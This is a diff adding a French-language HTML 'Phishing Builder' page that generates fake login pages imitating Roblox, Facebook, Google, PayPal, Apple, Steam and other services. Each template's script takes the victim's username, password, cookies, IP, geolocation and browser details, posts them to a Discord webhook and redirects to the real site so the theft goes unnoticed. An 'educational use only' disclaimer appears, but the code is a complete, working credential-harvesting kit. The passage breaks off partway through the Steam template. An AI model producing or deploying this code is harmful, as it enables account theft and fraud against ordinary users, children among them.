@@ -1,0 +1,409 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Phishing Builder - Menu Moderne</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', 'Segoe UI', system-ui, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(135deg, #0b1120 0%, #19233c 100%);
+            padding: 30px 20px;
+            color: #eee;
+        }
+
+        .container {
+            max-width: 1300px;
+            margin: 0 auto;
+        }
+
+        /* Header */
+        .header {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+        .header h1 {
+            font-size: 2.8rem;
+            background: linear-gradient(135deg, #a0c0ff, #3a7bd5);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 10px;
+            letter-spacing: -0.5px;
+        }
+        .header p {
+            color: #8e9cb0;
+            font-size: 1rem;
+        }
+        .badge {
+            background: rgba(255,255,255,0.1);
+            padding: 4px 12px;
+            border-radius: 40px;
+            font-size: 0.75rem;
+            display: inline-block;
+            margin-top: 12px;
+        }
+
+        /* Grid 2 colonnes */
+        .builder-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 30px;
+        }
+
+        /* Cartes */
+        .card {
+            background: rgba(18, 25, 45, 0.7);
+            backdrop-filter: blur(12px);
+            border-radius: 28px;
+            border: 1px solid rgba(255,255,255,0.1);
+            padding: 28px;
+            transition: 0.2s;
+        }
+        .card h3 {
+            font-size: 1.4rem;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border-left: 3px solid #3a7bd5;
+            padding-left: 15px;
+        }
+
+        /* Select & input */
+        .select-custom, .input-custom {
+            width: 100%;
+            padding: 14px 18px;
+            background: #0f1422;
+            border: 1px solid #2a3456;
+            border-radius: 18px;
+            color: white;
+            font-size: 1rem;
+            outline: none;
+            transition: 0.2s;
+            margin-bottom: 20px;
+        }
+        .select-custom:focus, .input-custom:focus {
+            border-color: #3a7bd5;
+            box-shadow: 0 0 0 3px rgba(58,123,213,0.2);
+        }
+
+        /* Bouton principal */
+        .btn-generate {
+            width: 100%;
+            background: linear-gradient(95deg, #2563eb, #3b82f6);
+            border: none;
+            padding: 14px;
+            border-radius: 40px;
+            font-weight: 600;
+            font-size: 1rem;
+            color: white;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-bottom: 20px;
+        }
+        .btn-generate:hover {
+            transform: scale(0.98);
+            background: linear-gradient(95deg, #1d4ed8, #2563eb);
+        }
+
+        /* Zone de sortie */
+        .output-area {
+            background: #0a0e18;
+            border-radius: 20px;
+            padding: 20px;
+            margin-top: 10px;
+        }
+        textarea {
+            width: 100%;
+            height: 450px;
+            background: #03060c;
+            border: 1px solid #2a3456;
+            border-radius: 16px;
+            padding: 16px;
+            color: #b0ffb0;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            resize: vertical;
+            white-space: pre-wrap;
+        }
+        .copy-btn {
+            background: #2ecc71;
+            color: #0a0e18;
+            border: none;
+            border-radius: 30px;
+            padding: 10px 24px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 15px;
+            transition: 0.1s;
+        }
+        .copy-btn:hover {
+            background: #27ae60;
+        }
+
+        /* Liste des cibles en petites icônes */
+        .target-badge {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+            margin-bottom: 20px;
+            padding: 5px 0;
+        }
+        .target-badge span {
+            background: rgba(58,123,213,0.2);
+            padding: 6px 14px;
+            border-radius: 40px;
+            font-size: 0.8rem;
+            border: 1px solid rgba(58,123,213,0.4);
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            font-size: 0.7rem;
+            opacity: 0.6;
+        }
+
+        @media (max-width: 800px) {
+            .builder-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <h1>🎭 PHISHING BUILDER</h1>
+        <p>Générateur de pages de hameçonnage – usage éducatif uniquement</p>
+        <div class="badge">⚠️ Ne collectez jamais de données réelles sans consentement explicite</div>
+    </div>
+
+    <div class="builder-grid">
+        <!-- Colonne gauche : configuration -->
+        <div class="card">
+            <h3>⚙️ Paramètres</h3>
+            <label style="display:block; margin-bottom: 6px;">🎯 Site cible</label>
+            <select id="targetSelect" class="select-custom">
+                <option value="roblox">Roblox (ultra réaliste)</option>
+                <option value="facebook">Facebook</option>
+                <option value="instagram">Instagram</option>
+                <option value="google">Google</option>
+                <option value="microsoft">Microsoft / Outlook</option>
+                <option value="twitter">Twitter (X)</option>
+                <option value="apple">Apple ID</option>
+                <option value="amazon">Amazon</option>
+                <option value="paypal">PayPal</option>
+                <option value="steam">Steam</option>
+                <option value="snapchat">Snapchat</option>
+                <option value="tiktok">TikTok</option>
+                <option value="whatsapp">WhatsApp Web</option>
+                <option value="discord">Discord</option>
+                <option value="linkedin">LinkedIn</option>
+            </select>
+
+            <label style="display:block; margin-bottom: 6px;">🔗 Webhook Discord (capture)</label>
+            <input type="url" id="webhookInput" class="input-custom" placeholder="https://discord.com/api/webhooks/..." value="https://discord.com/api/webhooks/...">
+
+            <button id="generateBtn" class="btn-generate">✨ GÉNÉRER LA PAGE ✨</button>
+
+            <div class="target-badge">
+                <span>📱 Roblox</span> <span>📘 Facebook</span> <span>📸 Instagram</span> <span>🔎 Google</span>
+                <span>🪟 Microsoft</span> <span>🐦 Twitter</span> <span>🍎 Apple</span> <span>📦 Amazon</span>
+                <span>💸 PayPal</span> <span>🎮 Steam</span> <span>👻 Snapchat</span> <span>🎵 TikTok</span>
+                <span>💬 WhatsApp</span> <span>🎧 Discord</span> <span>🔗 LinkedIn</span>
+            </div>
+        </div>
+
+        <!-- Colonne droite : résultat -->
+        <div class="card">
+            <h3>📄 Page générée</h3>
+            <div class="output-area">
+                <textarea id="outputCode" readonly placeholder="Cliquez sur Générer..."></textarea>
+                <button id="copyBtn" class="copy-btn">📋 Copier le code HTML</button>
+            </div>
+        </div>
+    </div>
+    <div class="footer">
+        ⚠️ Utilisation strictement éducative – Ne pas exploiter sans autorisation – Les pages générées redirigent vers le vrai site après capture.
+    </div>
+</div>
+
+<script>
+    // --------------------------------------------------------------
+    // TEMPLATES POUR CHAQUE CIBLE (structure identique mais contenu visuel spécifique)
+    // --------------------------------------------------------------
+    const templates = {
+        // --- Roblox (clone réaliste avec logo et style) ---
+        roblox: {
+            name: "Roblox",
+            realUrl: "https://www.roblox.com/home",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>Roblox - Connexion</title><style>*{margin:0;padding:0;box-sizing:border-box}body{background:#1a1e24;font-family:'Segoe UI',Arial;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#2b2e3b;border-radius:20px;padding:40px;width:380px;text-align:center;box-shadow:0 10px 25px rgba(0,0,0,0.5)}.logo{font-size:32px;font-weight:bold;margin-bottom:20px;color:#fff}h2{color:#fff;margin-bottom:25px}input{width:100%;background:#1e2027;border:1px solid #3a3e4a;border-radius:12px;padding:14px;margin:12px 0;color:#fff;font-size:16px}button{width:100%;background:#3b82f6;border:none;border-radius:12px;padding:14px;font-weight:bold;color:#fff;cursor:pointer}</style></head>
+<body><div class="card"><div class="logo">ROBLOX</div><h2>Connexion</h2><form id="loginForm"><input type="text" id="username" placeholder="Nom d'utilisateur / Email" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){try{const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip||'?',city:d.city||'?',region:d.region||'?',country:d.country_name||'?',lat:d.latitude||'?',lon:d.longitude||'?',isp:d.org||'?',tz:d.timezone||'?'}}catch(e){return{ip:'N/A',city:'?',region:'?',country:'?',lat:'?',lon:'?',isp:'?',tz:'?'}}}function getCookies(){return document.cookie||'(aucun)'}document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('username').value.trim(),p=document.getElementById('password').value;if(!u||!p)return;const g=await geo();const c=getCookies();const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Pseudo/Email     │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${c.substring(0,60)}\${c.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ User Agent       │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE ROBLOX** 🔐\\n'+table})});window.location.href='https://www.roblox.com/home';});</script></body></html>`
+        },
+        // --- Facebook ---
+        facebook: {
+            name: "Facebook",
+            realUrl: "https://www.facebook.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Facebook</title><style>body{background:#f0f2f5;font-family:Helvetica;display:flex;justify-content:center;align-items:center;height:100vh}.box{background:#fff;border-radius:8px;padding:40px;width:350px;box-shadow:0 2px 10px rgba(0,0,0,0.1)}h2{color:#1877f2;text-align:center}input{width:100%;padding:12px;margin:10px 0;border:1px solid #ddd;border-radius:6px}button{background:#1877f2;color:#fff;border:none;padding:12px;border-radius:6px;width:100%;font-weight:bold}</style></head>
+<body><div class="box"><h2>Facebook</h2><form id="loginForm"><input type="text" id="email" placeholder="Email ou téléphone" required><input type="password" id="pass" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('pass').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE FACEBOOK** 🔐\\n'+table})});window.location.href='https://www.facebook.com/';});</script></body></html>`
+        },
+        // Instagram
+        instagram: {
+            name: "Instagram",
+            realUrl: "https://www.instagram.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Instagram</title><style>body{background:#fafafa;font-family:-apple-system;display:flex;justify-content:center;align-items:center;height:100vh}.box{background:#fff;border:1px solid #dbdbdb;padding:40px;width:350px;text-align:center}h1{font-family:'Billabong',cursive;font-size:3rem}input{width:100%;padding:10px;margin:8px 0;border:1px solid #dbdbdb;border-radius:4px}button{background:#0095f6;color:#fff;border:none;padding:8px;border-radius:4px;width:100%;font-weight:bold}</style></head>
+<body><div class="box"><h1>Instagram</h1><form id="loginForm"><input type="text" id="username" placeholder="Nom d'utilisateur" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Pseudo           │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE INSTAGRAM** 🔐\\n'+table})});window.location.href='https://www.instagram.com/';});</script></body></html>`
+        },
+        // Google
+        google: {
+            name: "Google",
+            realUrl: "https://accounts.google.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Google</title><style>body{background:#fff;font-family:Roboto;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;border-radius:8px;padding:48px 40px;width:450px;box-shadow:0 2px 10px rgba(0,0,0,0.2)}h1{font-size:24px;font-weight:400}input{width:100%;padding:12px;margin:20px 0;border:1px solid #dadce0;border-radius:4px}button{background:#1a73e8;color:#fff;border:none;padding:12px;border-radius:4px;width:100%}</style></head>
+<body><div class="card"><h1>Connexion</h1><form id="loginForm"><input type="email" id="email" placeholder="Email ou téléphone" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Suivant</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📧 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE GOOGLE** 🔐\\n'+table})});window.location.href='https://accounts.google.com/';});</script></body></html>`
+        },
+        // Microsoft (Outlook)
+        microsoft: {
+            name: "Microsoft",
+            realUrl: "https://outlook.live.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Outlook</title><style>body{background:#2672ec;font-family:Segoe UI;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;border-radius:8px;padding:40px;width:400px;color:#000}h2{color:#2672ec}input{width:100%;padding:12px;margin:10px 0;border:1px solid #ccc;border-radius:4px}button{background:#2672ec;color:#fff;border:none;padding:12px;width:100%;border-radius:4px}</style></head>
+<body><div class="card"><h2>Se connecter à Outlook</h2><form id="loginForm"><input type="text" id="email" placeholder="Email, téléphone ou Skype" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Suivant</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📧 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE MICROSOFT** 🔐\\n'+table})});window.location.href='https://outlook.live.com/';});</script></body></html>`
+        },
+        // Twitter
+        twitter: {
+            name: "Twitter",
+            realUrl: "https://twitter.com/home",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>X / Twitter</title><style>body{background:#000;font-family:TwitterChirp;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#000;border:1px solid #2f3336;border-radius:16px;padding:32px;width:380px}.logo{font-size:32px;font-weight:bold;color:#fff;margin-bottom:20px}input{width:100%;background:#000;border:1px solid #2f3336;border-radius:4px;padding:12px;margin:12px 0;color:#fff}button{background:#1d9bf0;color:#fff;border:none;border-radius:20px;padding:12px;width:100%;font-weight:bold}</style></head>
+<body><div class="card"><div class="logo">𝕏</div><form id="loginForm"><input type="text" id="username" placeholder="Email, téléphone ou nom d'utilisateur" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Pseudo/Email     │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE TWITTER** 🔐\\n'+table})});window.location.href='https://twitter.com/home';});</script></body></html>`
+        },
+        // Apple ID
+        apple: {
+            name: "Apple",
+            realUrl: "https://appleid.apple.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Apple ID</title><style>body{background:#f5f5f7;font-family:-apple-system;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;border-radius:18px;padding:40px;width:380px;box-shadow:0 4px 20px rgba(0,0,0,0.1)}.logo{font-size:40px;text-align:center;margin-bottom:20px}input{width:100%;padding:12px;margin:12px 0;border:1px solid #ccc;border-radius:8px}button{background:#0071e3;color:#fff;border:none;border-radius:8px;padding:12px;width:100%}</style></head>
+<body><div class="card"><div class="logo">🍎</div><form id="loginForm"><input type="text" id="email" placeholder="Apple ID (email)" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 🍎 Apple ID         │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE APPLE** 🔐\\n'+table})});window.location.href='https://appleid.apple.com/';});</script></body></html>`
+        },
+        // Amazon
+        amazon: {
+            name: "Amazon",
+            realUrl: "https://www.amazon.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Amazon</title><style>body{background:#fff;font-family:Arial;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;padding:30px;width:350px;border-radius:8px;box-shadow:0 2px 5px rgba(0,0,0,0.1)}h2{color:#111}input{width:100%;padding:10px;margin:10px 0;border:1px solid #a6a6a6;border-radius:3px}button{background:#f0c14b;border:1px solid #a88734;width:100%;padding:10px;border-radius:3px;cursor:pointer}</style></head>
+<body><div class="card"><h2>Connexion Amazon</h2><form id="loginForm"><input type="email" id="email" placeholder="E-mail ou téléphone" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📧 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE AMAZON** 🔐\\n'+table})});window.location.href='https://www.amazon.com/';});</script></body></html>`
+        },
+        // PayPal
+        paypal: {
+            name: "PayPal",
+            realUrl: "https://www.paypal.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>PayPal</title><style>body{background:#fff;font-family:PayPal;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#fff;padding:40px;width:380px;border-radius:12px;box-shadow:0 2px 10px rgba(0,0,0,0.1)}h2{color:#003087}input{width:100%;padding:12px;margin:10px 0;border:1px solid #ccc;border-radius:6px}button{background:#003087;color:#fff;border:none;padding:12px;border-radius:30px;width:100%;font-weight:bold}</style></head>
+<body><div class="card"><h2>Connexion PayPal</h2><form id="loginForm"><input type="email" id="email" placeholder="Email" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('email').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 📧 Email            │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ \${g.isp}\\n│ 🕒 Fuseau (geo)     │ \${g.tz}\\n│ 🖥️ UA               │ \${ua.substring(0,70)}...\\n│ 📅 Timestamp        │ \${t}\\n└─────────────────────┴────────────────────────────────────────────────┘\\n\`\`\`;await fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone 🔐 **NOUVELLE CAPTURE PAYPAL** 🔐\\n'+table})});window.location.href='https://www.paypal.com/';});</script></body></html>`
+        },
+        // Steam
+        steam: {
+            name: "Steam",
+            realUrl: "https://store.steampowered.com/",
+            getHtml: (webhook) => `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>Steam</title><style>body{background:#1b2838;font-family:Arial;display:flex;justify-content:center;align-items:center;height:100vh}.card{background:#2a475e;padding:30px;border-radius:8px;width:360px}h2{color:#fff;text-align:center}input{width:100%;padding:10px;margin:10px 0;border:none;border-radius:2px}button{background:#67c1f5;color:#fff;border:none;padding:10px;width:100%;border-radius:2px}</style></head>
+<body><div class="card"><h2>Connexion Steam</h2><form id="loginForm"><input type="text" id="username" placeholder="Nom d'utilisateur" required><input type="password" id="password" placeholder="Mot de passe" required><button type="submit">Se connecter</button></form></div>
+<script>const WEBHOOK="${webhook}";async function geo(){const r=await fetch('https://ipapi.co/json/');const d=await r.json();return{ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,tz:d.timezone}};document.getElementById('loginForm').addEventListener('submit',async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const g=await geo();const cookies=document.cookie||'';const ua=navigator.userAgent;const t=new Date().toISOString().slice(0,19).replace('T',' ');const table=\`\`\`\\n┌─────────────────────┬────────────────────────────────────────────────┐\\n│ FIELD               │ VALUE                                          │\\n├─────────────────────┼────────────────────────────────────────────────┤\\n│ 👤 Pseudo           │ \${u}\\n│ 🥷🏿 Mot de passe     │ \${p}\\n│ 🍪 Cookies          │ \${cookies.substring(0,60)}\${cookies.length>60?'…':''}\\n│ 📍 IP               │ \${g.ip}\\n│ 🌍 Localisation     │ \${g.city}, \${g.region}, \${g.country}\\n│ 📌 Coordonnées      │ \${g.lat}, \${g.lon}\\n│ 🏢 FAI              │ 